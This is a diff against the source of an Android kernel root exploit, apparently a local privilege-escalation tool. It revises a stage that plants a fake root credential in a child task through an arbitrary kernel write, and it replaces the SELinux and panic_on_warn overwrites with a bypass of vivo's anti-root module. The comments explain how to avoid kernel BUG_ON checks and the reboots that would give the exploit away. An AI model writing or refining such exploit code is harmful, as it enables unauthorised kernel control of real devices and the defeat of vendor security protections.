@@ -5010,13 +5010,20 @@ int main(int argc, char **argv)
              * kernel, so a half done swap looks like "the write never
              * landed" and kills the child inside the kernel.
              */
-            g_write_value = fake_addr;
-            if (stage_write(g_child_task + OFF_TASK_CRED - 8, 3,
-                            "fake_realcred", raw, NULL))
-                park_forever("fake real_cred write failed");
-            g_write_value = 0;
-            logf("[+] task->real_cred=%#llx now points at %#llx\n",
-                 g_child_task + OFF_TASK_CRED - 8, fake_addr);
+            /*
+             * task->real_cred is deliberately left alone.  commit_creds()
+             * on this kernel carries BUG_ON(task->cred != task->real_cred),
+             * so a task whose two pointers differ may not commit creds.
+             * The child never does: it only forks, and the forked worker
+             * gets a fresh cred from copy_creds(), which sets both
+             * pointers to the same copy.  The worker then execs the shell
+             * with cred == real_cred, so its commit_creds() is fine.
+             *
+             * Writing real_cred as well is not an option: the second
+             * plant would have to publish a non-zero value, and rb_next()
+             * then walks into the fake cred and relinks it, which
+             * corrupts the uid word the child needs.
+             */
 
             /*
              * No uid repair is needed: the erase only dirties the gid/suid
@@ -5038,17 +5045,28 @@ int main(int argc, char **argv)
          */
         if (g_opt_writes)
         {
-            if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                            "selinux", raw, NULL))
-                park_forever("selinux write failed");
-            if (read_panic_on_warn() != 0 &&
-                stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                            "panic_on_warn", raw, NULL))
-                park_forever("panic_on_warn write failed");
+            /*
+             * Optional: clear the function list of the sys_exit
+             * tracepoint so that vivo's anti-root module cannot kill the
+             * tagged task when it exits.  The commit_creds() hook only
+             * tags the task, the kill comes from the sys_exit probe, so
+             * the shell works either way and this is only worth an extra
+             * plant if the shell dies on exit.
+             *
+             * There is no SELinux permissive write here any more: writing
+             * into selinux_state can clear its initialized flag, and a
+             * kernel without a loaded policy aborts every app it forks,
+             * which reboots the device.  The fake cred carries the kernel
+             * SELinux sid instead, so no policy change is needed.
+             */
+            if (defeat_vr(raw))
+                logf("[!] vr bypass missed; continuing anyway\n");
+            else
+                logf("[+] vr anti-root bypass installed\n");
         }
         else
         {
-            logf("[+] skipping the optional selinux/panic_on_warn writes\n");
+            logf("[+] skipping the optional vr bypass write\n");
         }
         if (g_samsung_stage)
         {
